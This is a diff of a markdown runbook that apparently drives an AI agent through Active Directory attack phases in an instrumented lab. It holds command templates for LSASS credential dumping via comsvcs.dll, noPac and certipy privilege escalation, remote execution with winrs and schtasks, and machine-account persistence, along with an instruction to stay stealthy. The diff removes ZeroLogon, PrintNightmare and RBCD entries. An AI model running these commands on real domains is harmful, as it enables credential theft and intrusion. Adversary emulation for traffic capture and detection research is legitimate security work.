@@ -23,7 +23,7 @@ This is the **shared runtime** for attacker phase skills. It does not contain a 
 Always `cd` to this skill root (`~/.config/opencode/skills/ad-attack`) before `python scripts/...`. Attacks stay object-driven and stateful:
 
 - `state.json` is the single source of truth for every command parameter. It holds three knowledge partitions — `domain`, `hosts`, and `users` — plus runtime `tickets`, `files`, `techniques`, and `notes`.
-- `changes.json` is the operator rollback ledger: every technique that mutates the target AD (new user, machine account, password reset, RBCD, DC config) must append one record. HolyFW does not revert the domain; the operator uses this file by hand.
+- `changes.json` is the operator rollback ledger: every technique that mutates the target AD (such as creating a user or machine account) must append one record. HolyFW does not revert the domain; the operator uses this file by hand.
 - Each technique id maps to exactly one command in the matching phase skill.
 - Every atomic action is bracketed by log capture. Live tshark is disabled. After the task, write a display-filter-only `{task_id}.txt`. Offline extract first slices the domain SPAN by the task time window, then applies that expression.
 
@@ -82,15 +82,11 @@ impacket is pure Python and runs natively on Windows; Kali is not required. Ever
 | `dcomexec` | `dcomexec.py` | `impacket-dcomexec` |
 | `smbclient` | `smbclient.py` | `impacket-smbclient` |
 | `addcomputer` | `addcomputer.py` | `impacket-addcomputer` |
-| `rbcd` | `rbcd.py` | `impacket-rbcd` |
-| `smbpasswd` | `smbpasswd.py` | `impacket-smbpasswd` |
 | `GetLAPSPassword` | `GetLAPSPassword.py` | `impacket-GetLAPSPassword` |
 | `dpapi` | `dpapi.py` | `impacket-dpapi` |
 | `reg` | `reg.py` | `impacket-reg` |
 | `printerbug` | `printerbug.py` | `impacket-printerbug` |
 | `goldenPac` | `goldenPac.py` | `impacket-goldenPac` |
-| `wmipersist` | `wmipersist.py` | `impacket-wmipersist` |
-| `restorepassword` | `restorepassword.py` | `impacket-restorepassword` |
 
 Additional tools used by the extended techniques:
 
@@ -98,9 +94,7 @@ Additional tools used by the extended techniques:
 |------|---------|-------------------------------|
 | `bloodhound` (bloodhound-python) | `discovery.bloodhound` | `python -m bloodhound -c All -u <user> -p <pw> -d <domain> -ns <dc-ip> --dns-tcp` (install: `pip install bloodhound`) |
 | `certipy` (certipy-ad) | `privesc.adcs-*`, `privesc.certifried` | `certipy find/req/auth/account` (install: `pip install certipy-ad`). If missing: `notes` + skip. |
-| `zerologon` | `privesc.zerologon` | `python -m zerologon <dc-netbios> <dc-ip>` then `secretsdump` / `restorepassword`. If missing: `notes` + skip. |
 | `noPac` | `privesc.nopac` | `python -m noPac <domain>/<user>:<pw> -dc-ip <dc> -dc-host <fqdn>`. If missing: `notes` + skip. |
-| `CVE_2021_1675` | `privesc.printnightmare` | `python -m CVE_2021_1675 ...` or lab `CVE-2021-1675.py`. If missing: `notes` + skip. Do not write a payload. |
 | `comsvcs.dll` (built-in) | `credential.lsass-dump` | `rundll32 C:\windows\system32\comsvcs.dll, MiniDump <pid> <out> full` |
 | `winrs` (built-in) | `lateral.exec-winrm`, `exfil.winrm` | `winrs -r:<fqdn> -u:<domain>\<user> -p:<pw> "cmd /c <cmd>"` |
 | `schtasks` (built-in) | `lateral.exec-schtasks`, `persistence.scheduled-task`, `privesc.schtask-system` | `schtasks /create ...` |
@@ -488,7 +482,7 @@ Attacker-owned/decided values that are not discovered facts:
 
 | Field | Meaning |
 |-------|---------|
-| `machine_account.name` / `password` | The machine account name (ends with `$`) and password created by `persistence.add-computer` and reused by `persistence.rbcd` |
+| `machine_account.name` / `password` | The machine account name (ends with `$`) and password created by `persistence.add-computer` |
 | `tools_dir` | Local directory that holds attacker tools (relative to the skill root or absolute) |
 | `tools[]` | Local benign payload filenames used by `lateral.tool-transfer`. The lab seed creates `lab-payload-1m.bin`, `lab-payload-20m.bin`, and `lab-payload-64m.bin`. |
 | `goal` | Long-term campaign objective used by the planner. |
@@ -506,7 +500,7 @@ Attacker-owned/decided values that are not discovered facts:
 
 ### 7. Environment-change ledger — `changes.json`
 
-Whenever a technique **creates or alters an object in the target domain** (not local tickets, pcaps, or `state.json` itself), append one record after the action succeeds. Do not revert the domain from this skill, except `privesc.zerologon`, which must restore the DC machine-account password in the same technique.
+Whenever a technique **creates or alters an object in the target domain** (not local tickets, pcaps, or `state.json` itself), append one record after the action succeeds. Do not revert the domain from this skill.
 
 ```
 python scripts/changes.py add '{"kind": "<kind>", "technique_id": "<technique-id>", "target": "<account-or-object>", "summary": "<what changed>", "reversal": "<operator command to undo>"}'
@@ -587,7 +581,6 @@ Common stale cases:
 | Share list changed / share gone | `hosts[n].shares` | `discovery.share-enum` |
 | Group membership changed | `users[n].groups` / `domain.groups[n]` | `discovery.group-enum` |
 | GPP credential rejected | `users[n]` | `credential.gpp-password` |
-| RBCD edge revoked | `domain.rbcd[n]` | `persistence.rbcd` |
 | Machine account no longer valid | `users[n]` (machine account) | `persistence.add-computer` |
 
 Do not retry the same failing command more than once; diagnose staleness and re-collect instead. Keep the whole campaign low-volume and stealthy.
